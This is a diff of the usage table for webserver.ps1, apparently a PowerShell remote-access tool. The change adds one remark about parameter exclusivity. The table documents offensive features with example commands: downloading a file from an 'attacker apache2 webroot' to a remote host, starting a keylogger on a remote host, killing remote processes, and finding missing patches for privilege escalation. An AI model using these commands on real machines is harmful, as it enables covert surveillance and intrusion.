@@ -105,7 +105,7 @@ If executed with administrator privileges then this cmdlet **add's one firewall 
 |-SKill  |Kill python (@webserver) remote proccess(s) in **'xx'** seconds<br />This parameter can not be used together with other parameters<br />**Kill the webserver in 2 seconds:** .\webserver.ps1 -SKill 2|int|0|
 |-Download|Downloads File from attacker apache2 webroot to @webserver remote<br />working directory (Remark: 'Double quotes are mandatory in value inputs')<br />This parameter can not be used together with other parameters<br />**Syntax:** .\webserver.ps1 -Download "\<apache2-IP\>,\<FileName.ps1\>"<br />**Download File:** .\webserver.ps1 -Download "192.168.1.73,Client.ps1"|string|False|
 |-Keylogger|Capture remote host keystrokes ($Env:TMP\void.exe\|void.log)<br />**Capture remote host keystrokes:** .\webserver.ps1 -Keylogger Start<br />**Stop keylogger process and delete files:** .\webserver.ps1 -Keylogger Stop|string|False|
-|-EOP|Find missing software patchs for privilege escalation<br />**Find missing software patchs:** .\webserver.ps1 -EOP True|string|False|
+|-EOP|Find missing software patchs for privilege escalation<br />This parameter can not be used together with other parameters<br />**Find missing software patchs:** .\webserver.ps1 -EOP True|string|False|
 
 ![rastamouse](https://user-images.githubusercontent.com/23490060/102531616-7d85e400-409a-11eb-95c7-2cb28da938dd.jpg)<br />
 
